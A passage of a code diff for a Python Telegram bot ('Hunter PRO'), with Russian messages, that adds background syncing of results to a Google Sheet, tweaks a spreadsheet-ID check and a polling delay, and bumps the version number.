+                ws.append_rows(rows_to_add, value_input_option="USER_ENTERED")
+            if chat_id:
+                bot.send_message(
+                    chat_id,
+                    f"☁️ <b>Синхронизация завершена!</b>\nДобавлено новых строк в Google Таблицу: <code>{len(rows_to_add)}</code>",
+                    parse_mode="HTML",
+                )
+        except Exception as exc:
+            if chat_id:
+                bot.send_message(
+                    chat_id,
+                    f"❌ <b>Ошибка при выгрузке:</b>\n<code>{html.escape(str(exc))}</code>",
+                    parse_mode="HTML",
+                )
+
+    threading.Thread(target=_worker, name="SheetsSyncAll", daemon=True).start()
 
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("db_"))
@@ -2186,7 +2467,7 @@ def start_search_command(message: types.Message):
     add_log("🚀 Старт поисковой сессии")
     trace(f"Запуск поиска в chat_id={message.chat.id}")
 
-    if SPREADSHEET_ID and (GOOGLE_CREDS_B64 or GOOGLE_CREDS_JSON_RAW):
+    if _extract_spreadsheet_id(SPREADSHEET_ID) and (GOOGLE_CREDS_B64 or GOOGLE_CREDS_JSON_RAW):
         threading.Thread(target=get_google_worksheet, name="SheetsInit", daemon=True).start()
 
     msg = bot.send_message(
@@ -2225,7 +2506,7 @@ def live_ui_updater(chat_id: int, msg_id: int) -> None:
             first_tick = False
             _sleep_respecting_stop(1.5)
         else:
-            _sleep_respecting_stop(4.0)
+            _sleep_respecting_stop(4.5)
 
 
 def update_progress_message(chat_id: int, msg_id: int, spinner_idx: int = 0) -> None:
@@ -2524,8 +2805,8 @@ if __name__ == "__main__":
         faulthandler.enable(all_threads=True)
     except Exception:
         pass
-    trace(f"Старт приложения Hunter PRO v8.9 (PID={os.getpid()})")
-    if SPREADSHEET_ID and (GOOGLE_CREDS_B64 or GOOGLE_CREDS_JSON_RAW):
+    trace(f"Старт приложения Hunter PRO v9.2 (PID={os.getpid()})")
+    if _extract_spreadsheet_id(SPREADSHEET_ID) and (GOOGLE_CREDS_B64 or GOOGLE_CREDS_JSON_RAW):
         threading.Thread(target=get_google_worksheet, name="SheetsStartup", daemon=True).start()
 
     threading.Thread(target=run_bot_polling, name="BotPolling", daemon=True).start()
